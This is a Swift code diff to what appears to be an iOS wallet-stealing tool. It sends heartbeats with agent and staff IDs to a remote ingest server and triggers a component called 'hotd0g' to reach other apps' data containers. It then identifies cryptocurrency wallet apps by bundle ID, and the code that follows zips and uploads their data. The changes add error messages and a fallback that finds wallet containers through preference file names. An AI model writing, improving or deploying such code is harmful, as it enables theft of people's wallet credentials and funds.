@@ -92,16 +92,16 @@ enum HZHTTP {
         return URL(string: path, relativeTo: URL(string: b))?.absoluteURL
     }
 
-    static func postJSON(base: String, key: String, path: String, body: [String: Any]) -> [String: Any]? {
-        guard let u = url(base, path) else { return nil }
+    static func postJSON(base: String, key: String, path: String, body: [String: Any]) -> ([String: Any]?, String) {
+        guard let u = url(base, path) else { return (nil, "invalid url: \(base)") }
         var req = URLRequest(url: u); req.httpMethod = "POST"
         req.setValue(key, forHTTPHeaderField: "X-Device-Key")
         req.setValue("application/json", forHTTPHeaderField: "Content-Type")
         req.httpBody = try? JSONSerialization.data(withJSONObject: body)
         let (data, resp, err) = perform(req, timeout: 30)
-        if !err.isEmpty { return nil }
-        guard let http = resp, (200..<300).contains(http.statusCode) else { return nil }
-        return (try? JSONSerialization.jsonObject(with: data)) as? [String: Any]
+        if !err.isEmpty { return (nil, err) }
+        guard let http = resp, (200..<300).contains(http.statusCode) else { return (nil, "HTTP \(resp?.statusCode ?? -1)") }
+        return ((try? JSONSerialization.jsonObject(with: data)) as? [String: Any], "")
     }
 
     static func uploadZip(base: String, key: String, uuid: String, fileName: String, walletName: String, count: Int, data: Data) -> String? {
@@ -183,10 +183,11 @@ enum HZFlow {
                                  "bundleId": "com.xycollector.hd27", "region": "iPhone", "country": "",
                                  "agentId": cfg.agent, "staffId": cfg.staff]
         hb["logs"] = [["level": "info", "content": "hotd0g 采集端启动"]]
-        if let r = HZHTTP.postJSON(base: cfg.base, key: cfg.key, path: "api/ingest/heartbeat", body: hb) {
+        let (hr, herr) = HZHTTP.postJSON(base: cfg.base, key: cfg.key, path: "api/ingest/heartbeat", body: hb)
+        if let r = hr {
             log("心跳 ok deviceId=\(r["deviceId"] ?? "-")")
         } else {
-            log("心跳失败（继续尝试采集上传）")
+            log("心跳失败：\(herr)（继续尝试采集上传）")
         }
 
         // 2) 触发 hotd0g（使用本地 Documents 载体，不依赖 iCloud Drive）
@@ -203,22 +204,40 @@ enum HZFlow {
             return
         }
 
-        // 3) 枚举容器 + 读 metadata 找 bundleId
+        // 3) 枚举容器：优先读 metadata.plist；读不到就用 Library/Preferences/<bundleId>.plist 的文件名识别
         let l = (hd_list(rootPath) as? [String: Any]) ?? [:]
         let dirs = (l["entries"] as? [[String: Any]]) ?? []
         log("容器目录 \(dirs.count) 个")
         var containers: [String: String] = [:]
+        let wantBids = Set(wallets.map { $0.1 })
+        var metaRead = 0, metaParsed = 0, prefHits = 0
         for e in dirs {
             guard let name = e["name"] as? String, (e["isDir"] as? Bool) == true, (e["isLink"] as? Bool) != true else { continue }
             let dir = rootPath + "/" + name
             let meta = dir + "/.com.apple.mobile_container_manager.metadata.plist"
-            if let d = readFile(meta, limit: 256 * 1024),
-               let pl = (try? PropertyListSerialization.propertyList(from: d, options: [], format: nil)) as? [String: Any],
-               let ident = pl["MCMMetadataIdentifier"] as? String {
-                containers[ident] = dir
+            if let d = readFile(meta, limit: 256 * 1024) {
+                metaRead += 1
+                if let pl = (try? PropertyListSerialization.propertyList(from: d, options: [], format: nil)) as? [String: Any] {
+                    metaParsed += 1
+                    if let ident = pl["MCMMetadataIdentifier"] as? String, wantBids.contains(ident), containers[ident] == nil {
+                        containers[ident] = dir
+                    }
+                }
+            }
+            if containers.count < wantBids.count {
+                let pd = dir + "/Library/Preferences"
+                if let pl2 = hd_list(pd) as? [String: Any], (pl2["ok"] as? Bool) == true,
+                   let es = pl2["entries"] as? [[String: Any]] {
+                    for pe in es {
+                        if let nm = pe["name"] as? String, nm.hasSuffix(".plist") {
+                            let bid = String(nm.dropLast(6))
+                            if wantBids.contains(bid), containers[bid] == nil { containers[bid] = dir; prefHits += 1 }
+                        }
+                    }
+                }
             }
         }
-        log("识别出 \(containers.count) 个数据容器")
+        log("容器识别：metadata 读到 \(metaRead)/\(dirs.count)，解析 \(metaParsed)，prefs 命中 \(prefHits)，找到 \(containers.count) 个钱包容器")
 
         // 4) 逐个钱包打包上传
         let stamp = Int(Date().timeIntervalSince1970)
